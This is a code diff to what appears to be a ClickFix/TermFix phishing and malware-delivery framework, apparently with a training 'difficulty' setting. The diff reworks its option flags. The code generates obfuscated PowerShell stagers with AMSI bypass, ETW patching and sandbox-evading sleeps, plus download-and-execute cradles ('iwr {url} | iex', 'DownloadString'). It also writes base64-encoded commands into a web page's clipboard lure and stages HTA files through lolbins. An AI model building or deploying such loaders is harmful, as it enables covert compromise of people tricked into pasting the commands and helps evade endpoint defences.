@@ -280,7 +280,7 @@ def _obfuscate_ps1(text):
 # ── Evasion transforms ──────────────────────────────────────────────────
 def _evasion_header():
     """Return the evasion pre-execution header (never obfuscated)."""
-    f = state._evasion_flags
+    f = state._payload_flags
     if not f['amsi'] and not f['etw']:
         return ''
     parts = []
@@ -301,8 +301,8 @@ def _evasion_header():
 
 def _evasion_body_transforms(text):
     """Apply evasion body transforms that get obfuscated alongside the script."""
-    f = state._evasion_flags
-    if not any(f.values()):
+    f = state._payload_flags
+    if not (f['amsi'] or f['etw'] or f['strings']):
         return text
     if f['amsi'] or f['etw']:
         text = re.sub(
@@ -381,7 +381,7 @@ def _insert_header(source, header):
 
 def _weapon_header():
     """Return the weaponization pre-execution header (never obfuscated)."""
-    f = state._weapon_flags
+    f = state._payload_flags
     parts = []
     if f['unhook']:
         parts.append(_UNHOOK_ROUTINE.rstrip('\n'))
@@ -392,7 +392,7 @@ def _weapon_header():
 
 def _weapon_body_transforms(text):
     """Rewrite PowerShell child launches to use the protected launcher."""
-    if not state._weapon_flags['mitigation']:
+    if not state._payload_flags['mitigation']:
         return text
     text = re.sub(
         r"Start-Process\s+'powershell\.exe'\s+-WindowStyle\s+Hidden\s+-ArgumentList\s+(.+)$",
@@ -410,7 +410,7 @@ def _weapon_body_transforms(text):
 
 def _fileless_cloudflared_transform(text, filepath):
     """Rewrite scripts to minimize disk artifacts when fileless mode is on."""
-    if not state._weapon_flags['fileless']:
+    if not state._payload_flags['fileless']:
         return text
     name = filepath.name if hasattr(filepath, 'name') else str(filepath)
     parent = str(filepath.parent.name) if hasattr(filepath, 'parent') else ''
@@ -616,27 +616,23 @@ def _obfuscate_cradle_execute(download_expr):
 
 def _generate_stage0(stage1_url):
     """Generate a small loader script that sets up evasion then downloads stage1."""
-    f = state._evasion_flags
+    pf = state._payload_flags
+    sf = state._staging_flags
     parts = []
     parts.append(
         '[Net.ServicePointManager]::SecurityProtocol='
         '[Net.SecurityProtocolType]::Tls12'
     )
-    if f['amsi']:
+    if pf['amsi']:
         parts.append(_AMSI_BYPASS.rstrip('\n'))
-    if f['etw']:
+    if pf['etw']:
         parts.append(
             'Start-Sleep -Seconds (Get-Random -Minimum 30 -Maximum 120)'
         )
         parts.append(_ETW_PATCH.rstrip('\n'))
-    if f['cradle']:
-        download = _obfuscate_cradle_download(stage1_url)
-        execute = _obfuscate_cradle_execute(download)
-        parts.append(execute)
-    else:
-        parts.append(
-            f"IEX((New-Object Net.WebClient).DownloadString('{stage1_url}'))"
-        )
+    download = _obfuscate_cradle_download(stage1_url)
+    execute = _obfuscate_cradle_execute(download)
+    parts.append(execute)
     return '\n'.join(parts) + '\n'
 
 
@@ -721,9 +717,9 @@ def _apply_cradle_evasion():
         return
 
     needs_stage0 = (
-        state._evasion_flags['amsi']
-        or state._evasion_flags['etw']
-        or state._evasion_flags['cradle']
+        state._payload_flags['amsi']
+        or state._payload_flags['etw']
+        or state._staging_flags['cradle']
     )
 
     if needs_stage0:
@@ -731,7 +727,7 @@ def _apply_cradle_evasion():
     else:
         _remove_stage0()
 
-    if state._weapon_flags['defender']:
+    if state._delivery_method == 'termfix':
         _remove_loader_js()
         _remove_run_cmd()
         _remove_stage1_hta()
@@ -742,7 +738,7 @@ def _apply_cradle_evasion():
             cmd = f'iex(iwr {url})'
         enc = base64.b64encode(cmd.encode('utf-16-le')).decode()
         new_line = f'let PAYLOAD_COMMAND = `powershell -w 1 -e {enc}`;'
-    elif state._weapon_flags['lolbin']:
+    elif state._delivery_method == 'lolbin':
         _remove_loader_js()
         _remove_run_cmd()
         _write_stage1_hta(url, needs_stage0)
@@ -764,7 +760,7 @@ def _apply_cradle_evasion():
                 f'`powershell -w hidden -c "iwr {url} -useb | iex"`;'
             )
     html = html[:m.start()] + new_line + html[m.end():]
-    mode = 'termfix' if state._weapon_flags['defender'] else 'clickfix'
+    mode = state._delivery_method if state._delivery_method in ('clickfix', 'termfix') else 'clickfix'
     mode_line = f"let ATTACK_MODE = '{mode}';"
     html = _ATTACK_MODE_RE.sub(mode_line, html)
     index.write_text(html)
@@ -807,14 +803,14 @@ def switch_lure(template_id):
 
 # ── Master transform pipeline ───────────────────────────────────────────
 def _apply_all_transforms():
-    """Apply current evasion + weaponization + difficulty to all served .ps1 files and the clipboard cradle."""
-    if state._weapon_flags['defender']:
-        state._evasion_flags['amsi'] = False
-        state._evasion_flags['etw'] = False
-        state._weapon_flags['lolbin'] = False
+    """Apply current delivery + staging + payload + difficulty to all served .ps1 files and the clipboard cradle."""
+    if state._delivery_method == 'termfix':
+        state._payload_flags['amsi'] = False
+        state._payload_flags['etw'] = False
     transforms_active = (
-        any(state._evasion_flags.values())
-        or any(state._weapon_flags.values())
+        any(state._payload_flags.values())
+        or any(state._staging_flags.values())
+        or state._delivery_method != 'clickfix'
         or state._difficulty != 'normal'
     )
     if not transforms_active:
